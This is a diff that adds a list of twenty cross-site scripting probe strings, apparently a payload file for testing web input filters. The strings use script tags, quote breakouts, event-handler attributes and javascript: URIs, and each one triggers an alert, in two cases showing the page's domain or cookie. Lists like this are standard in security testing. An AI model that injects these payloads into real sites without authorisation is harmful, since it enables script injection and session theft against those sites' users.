@@ -1,0 +1,20 @@
+<script>alert(1)</script>
+<ScRiPt>alert(document.domain)</sCrIpT>
+"><script>alert(1)</script>
+'><script>alert(1)</script>
+<img src=x onerror=alert(1)>
+<img src=x onerror="alert(document.cookie)">
+<svg onload=alert(1)>
+<svg/onload=alert(1)>
+<body onload=alert(1)>
+<iframe src="javascript:alert(1)"></iframe>
+<a href="javascript:alert(1)">x</a>
+<input autofocus onfocus=alert(1)>
+<details open ontoggle=alert(1)>
+<video><source onerror="alert(1)"></video>
+<marquee onstart=alert(1)>
+javascript:alert(1)
+" onmouseover="alert(1)
+' onfocus='alert(1)' autofocus='
+<math><mi xlink:href="javascript:alert(1)">x</mi></math>
+<object data="javascript:alert(1)"></object>
